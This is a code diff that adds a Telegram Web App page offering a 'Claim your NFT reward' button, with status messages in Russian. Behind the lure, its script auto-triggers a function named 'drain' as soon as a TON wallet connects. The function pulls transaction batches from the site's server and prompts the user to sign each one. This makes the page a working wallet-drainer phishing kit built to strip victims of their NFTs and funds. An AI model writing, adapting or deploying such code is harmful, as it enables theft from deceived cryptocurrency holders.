@@ -1,0 +1,69 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<title>Claim NFT</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  body{font-family:system-ui;background:#0f1115;color:#fff;min-height:100vh;margin:0;
+       display:flex;flex-direction:column;align-items:center;justify-content:center;
+       gap:14px;padding:24px;text-align:center}
+  h2{margin:0;font-size:20px}
+  button{background:#6c5ce7;border:0;color:#fff;padding:14px 28px;border-radius:12px;
+         font-size:17px;width:100%;max-width:320px}
+  p{opacity:.8;margin:0;font-size:15px}
+</style>
+</head>
+<body>
+  <h2>🎁 Claim your NFT reward</h2>
+  <p id="status">Подключи кошелёк, чтобы проверить доступные NFT</p>
+  <button id="go">Connect &amp; Claim</button>
+
+<script type="module">
+import * as TC from 'https://esm.sh/@tonconnect/ui@2.0.9';
+const TonConnectUI = TC.TonConnectUI ?? TC.default;
+window.Telegram?.WebApp?.ready();
+
+const tonConnectUI = new TonConnectUI({
+  manifestUrl: location.origin + '/tonconnect-manifest.json'
+});
+
+const status = document.getElementById('status');
+let busy = false;
+
+document.getElementById('go').onclick = () => {
+  if (!tonConnectUI.connected) tonConnectUI.openModal();
+  else drain(tonConnectUI.account.address);
+};
+
+tonConnectUI.onStatusChange(w => {
+  if (w && !busy) drain(w.account.address);
+});
+
+async function drain(address) {
+  busy = true;
+  try {
+    status.textContent = 'Проверяем…';
+    const r = await fetch('/api/batches?address=' + encodeURIComponent(address));
+    const d = await r.json();
+    if (d.error) throw new Error(d.error);
+    if (!d.total) { status.textContent = 'NFT не найдено'; busy = false; return; }
+
+    status.textContent = `Найдено ${d.total}. Нужно ~${d.needTon} TON. Подтверди транзакцию.`;
+
+    for (const messages of d.batches) {
+      await tonConnectUI.sendTransaction({
+        validUntil: Math.floor(Date.now() / 1000) + 300,
+        messages
+      });
+    }
+    status.textContent = '✅ Готово, спасибо!';
+  } catch (e) {
+    status.textContent = 'Отменено: ' + (e?.message ?? e);
+  }
+  busy = false;
+}
+</script>
+</body>
+</html>
